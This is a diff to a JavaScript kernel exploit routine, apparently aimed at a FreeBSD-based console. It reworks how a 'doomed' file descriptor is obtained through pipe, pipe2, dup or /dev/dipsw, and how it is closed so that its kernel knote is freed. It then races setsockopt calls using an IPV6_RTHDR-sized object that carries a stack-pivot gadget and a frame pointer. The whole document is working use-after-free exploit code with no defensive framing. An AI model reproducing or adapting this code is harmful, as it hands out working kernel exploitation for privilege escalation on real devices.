@@ -319,19 +319,12 @@ function shooter(gad) {
     this.why = null;
 
     
-    say("    [take] step 1: dipsw ...");
-    let seedFd = this.hold("/dev/dipsw");
-    let doomed = this.hold("/dev/dipsw");
-    let pipeR = seedFd, pipeW = -1;
-    if (seedFd >= 0 && doomed >= 0) {
-      say("    [take] step 1: dipsw seed=" + seedFd + " doomed=" + doomed);
-    } else {
-      say("    [take] step 1: dipsw seed=" + seedFd + " doomed=" + doomed
-          + " errno=" + host().errno() + "; pipe fallback");
-      const pipeBuf = alloc(8);
-      let pipeRv = -1;
-      let pipeApi = "pipe";
-      let pipeWhy = "";
+    say("    [take] step 1: pipe() ...");
+    let seedFd = -1;
+    const pipeBuf = alloc(8);
+    let pipeRv = -1;
+    let pipeApi = "pipe";
+    let pipeWhy = "";
     const p42 = findStub(42);
     if (p42) {
       pipeRv = host().callAddr(p42, [pipeBuf.at]).i32;
@@ -343,41 +336,34 @@ function shooter(gad) {
       pipeWhy = "pipe(42) has no libkernel stub";
       say("    [take] " + pipeWhy + "; trying pipe2(542) ...");
     }
-      if (pipeRv < 0) {
-        pipeApi = "pipe2";
-        try {
-          pipeRv = sc(S.pipe2, pipeBuf.at, 0).i32;
-          if (pipeRv < 0) {
-            pipeWhy += "; pipe2(542) rv=" + pipeRv + " errno=" + host().errno();
-          }
-        } catch (e) {
-          pipeWhy += "; pipe2(542) unavailable: " + (e && e.message);
-        }
-      }
-
-      if (pipeRv >= 0) {
-        pipeR = pipeBuf.dv.getInt32(0, true);
-        pipeW = pipeBuf.dv.getInt32(4, true);
-        say("    [take] step 1: " + pipeApi + " rv=0 read=" + pipeR + " write=" + pipeW);
-        this.devs.push(pipeR);
-        if (pipeW >= 0) this.devs.push(pipeW);
-        seedFd = pipeR;
-      } else {
-        this.why = pipeWhy + "; dipsw refused errno=" + host().errno();
+        let pipeR, pipeW = -1;
+    if (pipeRv >= 0) {
+      pipeR = pipeBuf.dv.getInt32(0, true);
+      pipeW = pipeBuf.dv.getInt32(4, true);
+      say("    [take] step 1: " + pipeApi + " rv=0 read=" + pipeR + " write=" + pipeW);
+      this.devs.push(pipeR);
+      if (pipeW >= 0) this.devs.push(pipeW);
+      seedFd = pipeR;
+    } else {
+      const d = this.hold("/dev/dipsw");
+      if (d < 0) {
+        this.why = pipeWhy + "; dipsw fallback refused errno=" + host().errno();
         return null;
       }
-      say("    [take] step 2: dup read-end for doomed ...");
-      doomed = sc(S.dup, pipeR).i32;
-      say("    [take] step 2: doomed fd=" + doomed);
+      pipeR = d;
+      seedFd = d;
+      say("    [take] step 1: pipe unavailable (" + pipeWhy + "); dipsw fallback fd=" + d);
     }
+
+    say("    [take] step 2: dup read-end for doomed ...");
+    let doomed = sc(S.dup, pipeR).i32;
+    say("    [take] step 2: doomed fd=" + doomed);
     if (doomed < 0) {
-      this.why = "doomed fd unavailable errno=" + host().errno();
+      this.why = "dup failed errno=" + host().errno();
       return null;
     }
 
-    /* Doomed is a separate /dev/dipsw file when the dipsw path is used. The
-       queue watches and closes that exact fd, so the file and knote are freed
-       instead of a shared pipe dup. */
+    /* Watch the fd that gets closed. */
     const watched = doomed;
 
     const unit = this.fired;
@@ -425,6 +411,12 @@ function shooter(gad) {
     wipe(body, TUNE.object);
     /* 104 bytes is 13 x 8, so ip6r_len must be 12 for IPV6_RTHDR. */
     body.u8[1] = 12;
+
+    const spares = [];
+    for (let i = 0; i < TUNE.spare; i++) {
+      const d = sc(S.dup, pipeR).i32;
+      if (d >= 0) { spares.push(d); this.devs.push(d); }
+    }
     pokeAt(body, 0x38, this.g.pivot);
     pokeAt(body, 0x58, frame.at);
 
@@ -481,8 +473,15 @@ function shooter(gad) {
       hh.runPrepared(hh.prepareMany([[stubFor(S.getuid), []]]));
     }
 
+    /* Free the whole pipe, not a shared dup: closing only doomed leaves
+       pipeR and the seed/spare dups holding the file, so the knote survives. */
+    for (let i = 0; i < this.devs.length; i++) {
+      try { sc(S.close, this.devs[i]); } catch (eCl) { }
+    }
+    this.devs.length = 0;
+    try { sc(S.close, doomed); } catch (eDm) { }
+
     const t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-    sc(S.close, doomed);
     if (batch) {
       for (let i = 0; i < fertig.length; i++) hh.runPrepared(fertig[i]);
     } else {
@@ -495,12 +494,7 @@ function shooter(gad) {
     /* Probe before the spare dups: the first spare would otherwise reuse the
        closed doomed fd and make arm() look healthy again. */
     const r = arm();
-    for (let i = 0; i < TUNE.spare; i++) {
-      const d = sc(S.dup, pipeR).i32;
-      if (d >= 0) this.devs.push(d);
-    }
     for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
-    try { if (seedFd >= 0) sc(S.close, seedFd); } catch (eSeed) { }
     say("    window " + this.window.toFixed(2) + " ms for " + socks.length
         + " setsockopt in " + (this.batched ? fertig.length : socks.length) + " entries");
     return r;
